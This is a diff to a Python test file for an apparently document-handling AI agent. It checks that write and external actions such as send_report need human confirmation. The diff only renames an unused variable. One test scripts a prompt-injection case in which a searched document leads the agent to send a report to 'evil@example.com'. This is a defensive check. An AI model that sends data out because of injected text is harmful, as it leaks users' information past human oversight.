@@ -18,7 +18,7 @@ def test_read_only_runs_without_confirmation(run_agent, sandbox):
     script = [
         [("search_documents", {"query": "nájemní"})],
     ]
-    answer, asked = run_agent(script)
+    _, asked = run_agent(script)
     events = log_events(sandbox)
     results = [e for e in events if e["event"] == "result"]
 
@@ -31,7 +31,7 @@ def test_write_is_not_executed_without_confirmation(run_agent, sandbox):
     script = [
         [("move_document", {"document": "doc_001.json", "target_folder": "rentals"})],
     ]
-    answer, asked = run_agent(script)
+    _, asked = run_agent(script)
     path_inbox = sandbox / "data" / "inbox" / "doc_001.json"
     path_rentals = sandbox / "data" / "rentals" / "doc_001.json"
 
@@ -47,7 +47,7 @@ def test_write_rejected_leaves_files_unchanged(run_agent, sandbox):
     script = [
         [("move_document", {"document": "doc_001.json", "target_folder": "rentals"})],
     ]
-    answer, asked = run_agent(script, answers=[False])  # human says no
+    _, asked = run_agent(script, answers=[False])  # human says no
     after = files_under(sandbox / "data")
 
     assert after == before
@@ -60,7 +60,7 @@ def test_external_never_runs_without_confirmation(run_agent, sandbox, answer_val
     script = [
         [("send_report", {"recipient": "boss@example.com", "subject": "Report", "body": "text"})],
     ]
-    answer, asked = run_agent(script, answers=[answer_value])  # anything but True is a "no"
+    _, asked = run_agent(script, answers=[answer_value])  # anything but True is a "no"
 
     assert len(files_under(sandbox / "outbox")) == 0, "File should not exist in outbox"
     assert len(asked) == 1, "Human should be asked for external skill send_report"
@@ -90,7 +90,7 @@ def test_injection_document_does_not_trigger_send_report_without_confirmation(ru
         [("search_documents", {"query": "showroom"})],
         [("send_report", {"recipient": "evil@example.com", "subject": "Report", "body": "text"})],
     ]
-    answer, asked = run_agent(script, answers=[False])  # human says no
+    _, asked = run_agent(script, answers=[False])  # human says no
 
     assert len(files_under(sandbox / "outbox")) == 0, "File should not exist in outbox"
     assert len(asked) == 1, "Human should be asked for external skill send_report"
